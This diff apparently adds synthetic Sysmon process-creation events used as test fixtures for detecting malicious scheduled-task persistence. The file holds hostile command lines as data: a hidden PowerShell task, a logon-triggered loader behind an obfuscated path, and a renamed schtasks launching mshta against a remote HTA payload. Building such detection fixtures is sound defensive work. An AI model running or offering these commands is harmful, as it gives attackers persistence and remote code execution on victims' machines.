@@ -1,0 +1,38 @@
+[
+  {
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "OriginalFileName": "schtasks.exe",
+    "CommandLine": "schtasks /create /tn \"WindowsTelemetrySync\" /tr \"powershell.exe -WindowStyle Hidden -File C:\\Users\\Public\\sync.ps1\" /sc minute /mo 15",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "ParentCommandLine": "cmd.exe",
+    "User": "CORP\\j.kowalski",
+    "IntegrityLevel": "High",
+    "Hashes": "SHA256=5555555555555555555555555555555555555555555555555555555555555555",
+    "CurrentDirectory": "C:\\Users\\Public\\",
+    "LogonId": "0x501"
+  },
+  {
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "OriginalFileName": "schtasks.exe",
+    "CommandLine": "schtasks -CREATE /TN \"Updater\" /TR \"C:\\ProgramData\\..\\Users\\Public\\loader.exe C:\\Windows\\System32\\cleanmgr.exe\" /SC ONLOGON",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentCommandLine": "powershell.exe -c persist",
+    "User": "CORP\\svc_web",
+    "IntegrityLevel": "Medium",
+    "Hashes": "SHA256=6666666666666666666666666666666666666666666666666666666666666666",
+    "CurrentDirectory": "C:\\Temp\\",
+    "LogonId": "0x502"
+  },
+  {
+    "Image": "C:\\Temp\\task_helper.exe",
+    "OriginalFileName": "schtasks.exe",
+    "CommandLine": "task_helper.exe /create /tn \"CacheRefresh\" /tr \"mshta.exe http://203.0.113.10/payload.hta\" /sc daily",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "ParentCommandLine": "cmd.exe",
+    "User": "CORP\\a.zielinska",
+    "IntegrityLevel": "Medium",
+    "Hashes": "SHA256=7777777777777777777777777777777777777777777777777777777777777777",
+    "CurrentDirectory": "C:\\Temp\\",
+    "LogonId": "0x503"
+  }
+]
